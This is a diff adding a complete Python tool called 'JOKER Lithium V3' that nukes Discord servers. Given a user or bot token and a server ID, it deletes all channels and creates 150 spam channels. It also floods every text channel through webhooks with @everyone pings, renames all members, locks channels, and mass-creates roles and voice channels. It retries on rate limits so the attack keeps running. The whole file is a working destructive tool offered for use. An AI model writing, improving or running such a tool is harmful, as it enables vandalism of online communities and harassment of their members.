@@ -1,0 +1,317 @@
+# ============================================================
+#  JOKER — LITHIUM V3 [SILENT TURBO EDITION]
+#  [DT] Destroy | [WS] Webhook Spam | [DA] Delete All
+#  [RA] Rename All | [LC] Lock All | [VC] Voice Chaos | [RS] Role Spam
+#  [S] Stop All Tasks
+# ============================================================
+
+import os
+import sys
+import subprocess
+import asyncio
+import random
+import time
+import re
+import shutil
+import aiohttp
+from datetime import datetime
+
+# ============================================================
+# 📦 1. AUTO-INSTALL DEPENDENCIES
+# ============================================================
+def pre_install():
+    required_libraries = {
+        "aiohttp": "aiohttp",
+        "colorama": "colorama",
+        "pystyle": "pystyle"
+    }
+    for lib, package in required_libraries.items():
+        try:
+            __import__(lib)
+        except ImportError:
+            subprocess.check_call([sys.executable, "-m", "pip", "install", package])
+    
+if __name__ == "__main__":
+    pre_install()
+
+from pystyle import Colors, Colorate, Center
+
+# ============================================================
+# 🎨 2. CONSOLE COLORS & UI
+# ============================================================
+class Color:
+    RED     = '\033[91m'
+    GREEN   = '\033[92m'
+    YELLOW  = '\033[93m'
+    BLUE    = '\033[94m'
+    RESET   = '\033[0m'
+    CYAN    = '\033[96m'
+    WHITE   = '\033[97m'
+    PURPLE  = '\033[95m'
+    GRAY    = '\033[90m'
+    BOLD    = '\033[1m'
+
+def clear_screen():
+    os.system('cls' if os.name == 'nt' else 'clear')
+
+def manual_center(text):
+    width = shutil.get_terminal_size().columns
+    lines = text.split('\n')
+    ansi_escape = re.compile(r'\x1B(?:[@-Z\\-_]|\[[0-?]*[ -/]*[@-~])')
+    max_w = 0
+    for line in lines:
+        clean = ansi_escape.sub('', line)
+        max_w = max(max_w, len(clean))
+    padding = max(0, (width - max_w) // 2)
+    return '\n'.join([(" " * padding) + line for line in lines])
+
+def get_joker_banner():
+    return """
+ ▄▄▄██▀▀▀▒█████   ██ ▄█▀▓█████  ██▀███  
+   ▒██  ▒██▒  ██▒ ██▄█▒ ▓█   ▀ ▓██ ▒ ██▒
+   ░██  ▒██░  ██▒▓███▄░ ▒███   ▓██ ░▄█ ▒
+▓██▄██▓ ▒██   ██░▓██ █▄ ▒▓█  ▄ ▒██▀▀█▄  
+ ▓███▒  ░ ████▓▒░▒██▒ █▄░▒████▒░██▓ ▒██▒
+ ▒▓▒▒░  ░ ▒░▒░▒░ ▒ ▒▒ ▓▒░░ ▒░ ░░ ▒▓ ░▒▓░
+ ▒ ░▒░    ░ ▒ ▒░ ░ ░▒ ▒░ ░ ░  ░  ░▒ ░ ▒░
+ ░ ░ ░  ░ ░ ░ ▒  ░ ░░ ░    ░     ░░   ░ 
+ ░   ░      ░ ░  ░  ░      ░  ░   ░     
+    """
+
+# ============================================================
+# ⚙️ 3. CONFIGURATION
+# ============================================================
+TOKEN_TYPE = "user"
+TOKEN = ""
+GUILD_ID = ""
+SPAM_MESSAGE = "🃏 JOKER IS COMING!!! 🃏 @everyone @here"
+EMOJI_POOL = ["💥", "🎲", "💣", "♛", "♣︎", "♢", "♠︎", "🎮", "👽", "🤡", "👾", "🃏"]
+ROOM_NAME = "ﾌㄖҜ乇尺"
+NUM_CHANNELS = 150
+MAX_CONCURRENCY = 100 # Turbo Speed Limit
+
+# ============================================================
+# 🔧 4. STATE
+# ============================================================
+stop_flag = False
+current_task = None
+
+# ============================================================
+# 🌐 5. DISCORD HTTP CLIENT (SILENT TURBO)
+# ============================================================
+class DiscordClient:
+    API = "https://discord.com/api/v9"
+
+    def __init__(self, token, token_type):
+        self.token = token
+        self.token_type = token_type
+        self.base_headers = {
+            "Authorization": f"Bot {self.token}" if self.token_type == "bot" else self.token,
+            "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
+            "Content-Type": "application/json"
+        }
+        self.semaphore = asyncio.Semaphore(MAX_CONCURRENCY)
+
+    async def request(self, method, path, json_data=None, max_retries=10):
+        url = f"{self.API}{path}"
+        async with self.semaphore:
+            for _ in range(max_retries):
+                if stop_flag: return None
+                try:
+                    async with aiohttp.ClientSession(headers=self.base_headers) as session:
+                        async with session.request(method, url, json=json_data) as resp:
+                            if resp.status == 429:
+                                data = await resp.json()
+                                wait = data.get("retry_after", 1.0)
+                                await asyncio.sleep(wait + 0.05)
+                                continue
+                            return resp
+                except:
+                    await asyncio.sleep(0.5)
+        return None
+
+    async def get(self, path): return await self.request("GET", path)
+    async def post(self, path, json_data): return await self.request("POST", path, json_data=json_data)
+    async def delete(self, path): return await self.request("DELETE", path)
+    async def patch(self, path, json_data): return await self.request("PATCH", path, json_data=json_data)
+    async def put(self, path, json_data=None): return await self.request("PUT", path, json_data=json_data)
+
+# ============================================================
+# 🛠️ 6. SILENT FUNCTIONS (NO LOGGING)
+# ============================================================
+
+async def func_destroy(client, guild_id):
+    log("Destruction in progress...", Color.RED)
+    resp = await client.get(f"/guilds/{guild_id}/channels")
+    if resp and resp.status == 200:
+        channels = await resp.json()
+        tasks = [asyncio.create_task(client.delete(f"/channels/{c['id']}")) for c in channels]
+        for _ in range(NUM_CHANNELS):
+            name = f"{random.choice(EMOJI_POOL)}-{ROOM_NAME}-{random.choice(EMOJI_POOL)}"
+            tasks.append(asyncio.create_task(client.post(f"/guilds/{guild_id}/channels", {"name": name, "type": 0})))
+        await asyncio.gather(*tasks, return_exceptions=True)
+    log("Destruction finished.", Color.GREEN)
+
+async def func_rename_all(client, guild_id, new_nick="JOKER WAS HERE"):
+    log(f"Renaming to: {new_nick}", Color.YELLOW)
+    resp = await client.get(f"/guilds/{guild_id}/members?limit=1000")
+    if resp and resp.status == 200:
+        members = await resp.json()
+        tasks = [asyncio.create_task(client.patch(f"/guilds/{guild_id}/members/{m['user']['id']}", {"nick": new_nick})) for m in members if 'user' in m]
+        await asyncio.gather(*tasks, return_exceptions=True)
+    log("Mass Rename finished.", Color.GREEN)
+
+async def func_lock_all(client, guild_id):
+    log("Locking all channels...", Color.RED)
+    resp = await client.get(f"/guilds/{guild_id}/channels")
+    if resp and resp.status == 200:
+        channels = await resp.json()
+        tasks = [asyncio.create_task(client.put(f"/channels/{c['id']}/permissions/{guild_id}", {"allow": "0", "deny": "2048", "type": 0})) for c in channels]
+        await asyncio.gather(*tasks, return_exceptions=True)
+    log("Locking finished.", Color.GREEN)
+
+async def func_voice_chaos(client, guild_id):
+    log("Creating Voice Chaos...", Color.CYAN)
+    tasks = [asyncio.create_task(client.post(f"/guilds/{guild_id}/channels", {"name": f"🔊-{random.choice(EMOJI_POOL)}-JOKER-{random.choice(EMOJI_POOL)}", "type": 2})) for _ in range(50)]
+    await asyncio.gather(*tasks, return_exceptions=True)
+    log("Voice Chaos finished.", Color.GREEN)
+
+async def func_role_spam(client, guild_id):
+    log("Spamming Roles...", Color.PURPLE)
+    tasks = [asyncio.create_task(client.post(f"/guilds/{guild_id}/roles", {"name": f"JOKER-{random.randint(100,999)}", "color": random.randint(0, 0xFFFFFF)})) for _ in range(50)]
+    await asyncio.gather(*tasks, return_exceptions=True)
+    log("Role Spam finished.", Color.GREEN)
+
+async def func_webhook_spam(client, guild_id):
+    log("Flooding Webhooks...", Color.YELLOW)
+    resp = await client.get(f"/guilds/{guild_id}/channels")
+    if resp and resp.status == 200:
+        channels = await resp.json()
+        text_channels = [c for c in channels if c['type'] == 0]
+        
+        async def spam_worker(ch_id):
+            w_resp = await client.post(f"/channels/{ch_id}/webhooks", {"name": "JOKER"})
+            if w_resp and w_resp.status == 200:
+                w = await w_resp.json()
+                url = f"https://discord.com/api/webhooks/{w['id']}/{w['token']}"
+                async with aiohttp.ClientSession() as session:
+                    for _ in range(10): # Increased spam count
+                        if stop_flag: break
+                        await session.post(url, json={"content": SPAM_MESSAGE})
+                        await asyncio.sleep(0.1)
+
+        tasks = [asyncio.create_task(spam_worker(c['id'])) for c in text_channels]
+        await asyncio.gather(*tasks, return_exceptions=True)
+    log("Webhook Spam finished.", Color.GREEN)
+
+# ============================================================
+# ⏳ 7. LOADING & UI
+# ============================================================
+async def show_loading(label, duration=1.0):
+    width = 40
+    term_w = shutil.get_terminal_size().columns
+    bar_start = max(0, (term_w - width) // 2)
+    for i in range(101):
+        filled = int(width * i / 100)
+        bar = f"{Color.RED}█{Color.RESET}" * filled + f"{Color.GRAY}░{Color.RESET}" * (width - filled)
+        line = f"{' ' * bar_start}{Color.WHITE}[{bar}{Color.WHITE}] {Color.RED}{i}% {Color.WHITE}{label}{Color.RESET}"
+        print("\r" + line, end="", flush=True)
+        await asyncio.sleep(duration / 100)
+    print()
+
+def log(msg, color=Color.WHITE):
+    # Only status logs, no spammy per-action logs
+    t = datetime.now().strftime("%H:%M:%S")
+    print(manual_center(f"{Color.GRAY}[{t}] {color}{msg}{Color.RESET}"))
+
+def print_header():
+    clear_screen()
+    banner = get_joker_banner()
+    print(Colorate.Horizontal(Colors.green_to_white, Center.Center(banner)))
+    print(manual_center(f"{Color.RED}{'═'*50}{Color.RESET}"))
+    print(manual_center(f"{Color.WHITE}JOKER LITHIUM V3 {Color.GRAY}| {Color.RED}SILENT TURBO EDITION{Color.RESET}"))
+    print(manual_center(f"{Color.RED}{'═'*50}{Color.RESET}"))
+    print()
+
+def print_menu():
+    print_header()
+    menu_box = [
+        "╔═════════════════════════════════════════════════════╗",
+        f"║  [{Color.RED}01{Color.RESET}] Destroy Server      [{Color.RED}02{Color.RESET}] Webhook Spam      ║",
+        f"║  [{Color.RED}03{Color.RESET}] Delete Everything   [{Color.RED}04{Color.RESET}] Rename All        ║",
+        f"║  [{Color.RED}05{Color.RESET}] Lock All Channels   [{Color.RED}06{Color.RESET}] Voice Chaos       ║",
+        f"║  [{Color.RED}07{Color.RESET}] Role Spam           [{Color.RED}08{Color.RESET}] Clear Console     ║",
+        f"║  [{Color.RED} S{Color.RESET}] Stop All Tasks                                ║",
+        "╚═════════════════════════════════════════════════════╝"
+    ]
+    print(Colorate.Horizontal(Colors.green_to_white, Center.Center('\n'.join(menu_box))))
+    # Red System Status
+    print(manual_center(f"{Color.RED}System Ready!{Color.RESET}"))
+    print(f"\n{Color.GREEN}» {Color.WHITE}Choice Input {Color.RED}: {Color.RESET}", end="", flush=True)
+
+# ============================================================
+# 🚀 8. MAIN FLOW
+# ============================================================
+async def async_main():
+    global TOKEN, GUILD_ID, TOKEN_TYPE, stop_flag
+    
+    print_header()
+    print(f"{Color.GREEN}» {Color.WHITE}1. USER Token\n{Color.GREEN}» {Color.WHITE}2. BOT Token")
+    tt = input(f"{Color.GREEN}» {Color.WHITE}Select {Color.RED}: {Color.RESET}").strip()
+    TOKEN_TYPE = "user" if tt == "1" else "bot"
+    
+    TOKEN = input(f"{Color.GREEN}» {Color.WHITE}Enter Token {Color.RED}: {Color.RESET}").strip()
+    GUILD_ID = input(f"{Color.GREEN}» {Color.WHITE}Enter Guild ID {Color.RED}: {Color.RESET}").strip()
+    
+    client = DiscordClient(TOKEN, TOKEN_TYPE)
+    await show_loading("Initializing Turbo Mode...", 0.8)
+    
+    user_resp = await client.get("/users/@me")
+    if not user_resp or user_resp.status != 200:
+        print(f"{Color.RED}[!] Invalid Token!{Color.RESET}")
+        return
+    
+    while True:
+        print_menu()
+        choice = input().strip().upper()
+        stop_flag = False
+        
+        if choice == "S":
+            stop_flag = True
+            log("STOPPING ALL TASKS...", Color.YELLOW)
+            await asyncio.sleep(0.5)
+            continue
+            
+        if choice == "01":
+            await show_loading("Destroying...", 0.5)
+            asyncio.create_task(func_destroy(client, GUILD_ID))
+        elif choice == "02":
+            await show_loading("Spamming...", 0.5)
+            asyncio.create_task(func_webhook_spam(client, GUILD_ID))
+        elif choice == "03":
+            await show_loading("Wiping...", 0.5)
+            asyncio.create_task(func_destroy(client, GUILD_ID))
+        elif choice == "04":
+            nick = input(f"{Color.GREEN}» {Color.WHITE}New Nickname {Color.RED}: {Color.RESET}").strip()
+            await show_loading("Renaming...", 0.5)
+            asyncio.create_task(func_rename_all(client, GUILD_ID, nick))
+        elif choice == "05":
+            await show_loading("Locking...", 0.5)
+            asyncio.create_task(func_lock_all(client, GUILD_ID))
+        elif choice == "06":
+            await show_loading("Voice Chaos...", 0.5)
+            asyncio.create_task(func_voice_chaos(client, GUILD_ID))
+        elif choice == "07":
+            await show_loading("Role Spam...", 0.5)
+            asyncio.create_task(func_role_spam(client, GUILD_ID))
+        elif choice == "08":
+            clear_screen()
+        
+        # Wait a bit before returning to menu to let user see the status
+        await asyncio.sleep(1.0)
+
+if __name__ == "__main__":
+    try:
+        asyncio.run(async_main())
+    except KeyboardInterrupt:
+        pass
